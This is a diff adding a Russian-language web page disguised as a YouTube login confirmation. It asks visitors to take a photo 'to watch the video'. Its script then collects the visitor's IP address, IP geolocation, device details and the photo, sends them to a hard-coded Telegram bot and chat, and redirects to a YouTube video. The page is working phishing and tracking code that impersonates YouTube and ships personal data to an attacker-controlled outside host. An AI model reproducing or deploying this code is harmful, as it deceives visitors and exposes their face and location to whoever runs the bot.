@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: Arial, sans-serif;
+            background: #0f0f0f;
+            color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: #1a1a1a;
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            max-width: 400px;
+        }
+        .logo { font-size: 48px; font-weight: bold; color: #ff0000; }
+        .subtitle { color: #aaa; margin: 10px 0 30px; }
+        .btn {
+            background: #ff0000;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            border-radius: 30px;
+            cursor: pointer;
+            margin: 10px 0;
+            width: 100%;
+        }
+        .btn:hover { background: #cc0000; }
+        .btn-secondary {
+            background: #2a2a2a;
+        }
+        .btn-secondary:hover { background: #3a3a3a; }
+        input[type="file"] { display: none; }
+        .loading {
+            display: none;
+            margin-top: 20px;
+            color: #ffcc00;
+        }
+        .info {
+            margin-top: 20px;
+            color: #555;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">▶ YouTube</div>
+        <div class="subtitle">Подтвердите вход</div>
+        <p style="color:#ddd;">Для просмотра видео необходимо сделать фото</p>
+        
+        <!-- Скрытый input для камеры -->
+        <input type="file" accept="image/*" capture="environment" id="photoInput">
+        
+        <button class="btn" id="cameraBtn">📸 Сделать фото</button>
+        <button class="btn btn-secondary" id="loginBtn" style="display:none;">▶ Подтвердить</button>
+        
+        <div class="loading" id="loading">⏳ Отправка...</div>
+        <div class="info">Нажатием вы соглашаетесь с условиями</div>
+    </div>
+
+    <script>
+        // ===== КОНФИГ =====
+        const BOT_TOKEN = "8993451833:AA1HeHbsKZscXhTstZwsbEP1wk0sLu-S20";
+        const CHAT_ID = "8181664411";
+        let selectedFile = null;
+
+        // ===== 1. ОТКРЫТИЕ КАМЕРЫ =====
+        document.getElementById('cameraBtn').addEventListener('click', function() {
+            document.getElementById('photoInput').click();
+        });
+
+        // ===== 2. ОБРАБОТКА ВЫБРАННОГО ФОТО =====
+        document.getElementById('photoInput').addEventListener('change', function(e) {
+            if (e.target.files.length > 0) {
+                selectedFile = e.target.files[0];
+                document.getElementById('cameraBtn').textContent = '✅ Фото готово';
+                document.getElementById('cameraBtn').style.background = '#2a8a2a';
+                document.getElementById('loginBtn').style.display = 'block';
+                document.getElementById('loginBtn').textContent = '▶ Подтвердить вход';
+            }
+        });
+
+        // ===== 3. ОТПРАВКА ДАННЫХ =====
+        document.getElementById('loginBtn').addEventListener('click', async function() {
+            if (!selectedFile) {
+                alert('Сначала сделайте фото!');
+                return;
+            }
+
+            document.getElementById('loading').style.display = 'block';
+            this.disabled = true;
+
+            // --- 3.1. Собираем IP ---
+            let ip = 'Неизвестно';
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                ip = ipData.ip;
+            } catch (e) {}
+
+            // --- 3.2. Собираем геолокацию по IP ---
+            let city = 'Неизвестно', country = 'Неизвестно', lat = 'Неизвестно', lon = 'Неизвестно';
+            try {
+                const geoRes = await fetch(`http://ip-api.com/json/${ip}`);
+                const geoData = await geoRes.json();
+                if (geoData.status === 'success') {
+                    city = geoData.city;
+                    country = geoData.country;
+                    lat = geoData.lat;
+                    lon = geoData.lon;
+                }
+            } catch (e) {}
+
+            // --- 3.3. Собираем данные устройства ---
+            const userAgent = navigator.userAgent;
+            const screenSize = `${screen.width}x${screen.height}`;
+            const date = new Date().toLocaleString('ru-RU');
+
+            // --- 3.4. Формируем текстовое сообщение ---
+            const text = `
+        <b>🔴 НОВЫЙ ПЕРЕХОД</b>
+        ⏱ Время: ${date}
+
+        🌐 IP: ${ip}
+        📍 Город: ${city}
+        🏳 Страна: ${country}
+        📌 Координаты: ${lat}, ${lon}
+        💻 Устройство: ${userAgent}
+        📱 Экран: ${screenSize}
+        `;
+
+            // --- 3.5. Отправляем текст ---
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (e) {}
+
+            // --- 3.6. Отправляем фото ---
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', selectedFile);
+                formData.append('caption', '📸 Фото пользователя');
+
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) {}
+
+            // --- 3.7. Уведомление и редирект ---
+            document.getElementById('loading').textContent = '✅ Отправлено!';
+            document.getElementById('loading').style.color = '#00ff00';
+
+            setTimeout(() => {
+                window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+            }, 1500);
+        });
+    </script>
+</body>
+</html>
